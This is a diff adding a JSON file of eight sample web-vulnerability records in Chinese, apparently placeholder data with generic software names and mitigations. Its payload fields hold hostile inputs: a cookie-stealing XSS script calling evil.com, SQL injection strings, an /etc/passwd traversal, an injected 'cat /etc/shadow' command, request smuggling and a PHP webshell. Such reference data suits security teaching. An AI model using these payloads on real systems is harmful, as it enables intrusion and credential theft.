@@ -1,0 +1,74 @@
+[
+  {
+    "id": "CVE-2024-1234",
+    "type": "sql_injection",
+    "title": "某 CMS 系统 SQL 注入漏洞",
+    "description": "某开源 CMS 系统的搜索功能未对用户输入进行参数化查询处理，攻击者可通过 url 参数传入恶意 SQL 语句，导致数据库信息泄露。",
+    "payload_example": "?id=1' AND SLEEP(5)--",
+    "affected_software": "CMS v2.1",
+    "mitigation": "使用参数化查询，对用户输入进行严格过滤"
+  },
+  {
+    "id": "CVE-2024-5678",
+    "type": "xss",
+    "title": "某电商平台存储型 XSS",
+    "description": "某电商平台用户评论功能未对 HTML 标签进行转义，攻击者可提交恶意脚本代码，当其他用户浏览评论时执行，窃取用户 Cookie 和会话信息。",
+    "payload_example": "<script>document.location='http://evil.com/steal?cookie='+document.cookie</script>",
+    "affected_software": "Shop v3.0",
+    "mitigation": "输出 HTML 转义，使用 Content-Security-Policy 头"
+  },
+  {
+    "id": "CVE-2024-9012",
+    "type": "file_inclusion_or_path_traversal",
+    "title": "某论坛系统本地文件包含漏洞",
+    "description": "某论坛系统的模板加载功能未对参数进行路径合法性校验，攻击者可通过目录穿越读取服务器上的敏感文件，如 /etc/passwd、数据库配置文件等。",
+    "payload_example": "?template=../../../../etc/passwd",
+    "affected_software": "Forum v1.5",
+    "mitigation": "限制文件路径在白名单内，禁用危险的 PHP 函数"
+  },
+  {
+    "id": "CVE-2024-3456",
+    "type": "command_execution_or_rce",
+    "title": "某运维平台远程命令执行",
+    "description": "某运维管理平台的 Ping 功能未对用户输入的 IP 地址进行过滤，攻击者可通过命令拼接符执行任意系统命令，获取服务器控制权。",
+    "payload_example": "?ip=127.0.0.1;cat /etc/shadow",
+    "affected_software": "OpsCenter v2.0",
+    "mitigation": "禁止使用命令执行函数，对用户输入做白名单校验"
+  },
+  {
+    "id": "CVE-2024-7890",
+    "type": "header_or_protocol_attack",
+    "title": "HTTP 请求走私攻击",
+    "description": "某反向代理服务器在处理 Content-Length 与 Transfer-Encoding 冲突的请求时存在解析差异，导致请求走私攻击，可绕过安全控制访问后端资源。",
+    "payload_example": "POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET /admin HTTP/1.1",
+    "affected_software": "Proxy v1.8",
+    "mitigation": "统一 HTTP 解析逻辑，拒绝歧义请求头"
+  },
+  {
+    "id": "CVE-2024-2345",
+    "type": "sql_injection",
+    "title": "某 OA 系统登录页面 SQL 盲注",
+    "description": "某 OA 系统登录页面对用户名参数未进行充分校验，攻击者可利用布尔盲注逐字符猜测数据库内容，提取管理员凭证。",
+    "payload_example": "username=admin' AND SUBSTRING(password,1,1)='a' --&password=xxx",
+    "affected_software": "OA v4.2",
+    "mitigation": "使用 ORM 框架替代原生 SQL 拼接"
+  },
+  {
+    "id": "CVE-2024-6789",
+    "type": "xss",
+    "title": "某博客系统反射型 XSS",
+    "description": "某博客系统的搜索关键词未经过滤直接展示在页面中，攻击者可构造恶意链接诱导用户点击，在用户浏览器中执行任意 JavaScript 代码。",
+    "payload_example": "/search?q=<img src=x onerror=alert('XSS')>",
+    "affected_software": "Blog v1.2",
+    "mitigation": "对输出内容进行 HTML 实体编码"
+  },
+  {
+    "id": "CVE-2024-1112",
+    "type": "command_execution_or_rce",
+    "title": "某文件上传功能导致 RCE",
+    "description": "某系统的文件上传功能未对上传文件类型进行严格校验，攻击者可通过上传恶意 PHP 脚本（如伪装为图片）获取 WebShell 权限，完全控制服务器。",
+    "payload_example": "上传文件包含 <?php system($_GET['cmd']); ?>",
+    "affected_software": "FileServer v3.1",
+    "mitigation": "限制上传文件类型，关闭上传目录的执行权限"
+  }
+]
